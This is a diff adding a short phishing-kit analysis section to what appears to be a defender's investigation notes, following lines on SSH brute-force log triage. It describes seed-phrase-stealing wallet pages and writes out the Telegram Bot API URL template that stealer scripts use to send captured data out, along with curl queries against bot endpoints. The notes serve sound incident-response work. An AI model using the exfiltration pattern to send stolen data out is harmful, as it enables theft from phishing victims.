@@ -61,3 +61,13 @@
 - Success login line: "Accepted password"
 - RFC1918 private (internal): 10.0.0.0/8, 172.16-31.x, 192.168.x
 - Close brute-force case: cross-reference who-failed vs who-logged-in. No overlap = no compromise.
+## Phishing kit analysis
+- Signal vs noise: malicious kit = small handmade files hidden inside a big cloned legit framework. Check tiny odd files (small .php, /log folder).
+- Fake wallet-connect page steals the seed phrase.
+- Stealer is often a small PHP script.
+- Exfil via Telegram Bot API:
+  https://api.telegram.org/bot<TOKEN>/sendMessage?chat_id=<ID>&text=<data>
+  needs: bot TOKEN + chat_id (both hardcoded in the script)
+- Query a bot: curl https://api.telegram.org/bot<TOKEN>/getMe   (also /getUpdates)
+- wc -l can be off by 1 if file has no trailing newline -> count what you see.
+- IOCs decay: infra gets taken down (401/404 = dead token). Capture evidence live.
